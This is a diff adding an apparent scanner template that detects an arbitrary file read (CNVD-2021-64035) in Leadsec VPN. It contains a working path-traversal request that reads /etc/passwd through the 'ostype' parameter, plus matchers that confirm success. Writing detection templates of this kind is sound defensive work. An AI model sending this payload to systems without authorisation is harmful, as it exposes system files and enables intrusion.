@@ -1,0 +1,33 @@
+id: CNVD-2021-64035
+info:
+  name: Leadsec VPN - Arbitrary File Read
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2024
+  - lfi
+  - leadsec
+  - vpn
+  - vuln
+requests:
+- raw:
+  - 'GET /vpn/user/download/client?ostype=../../../../../../../../../etc/passwd HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - appframe
+  - type: status
+    status:
+    - 200
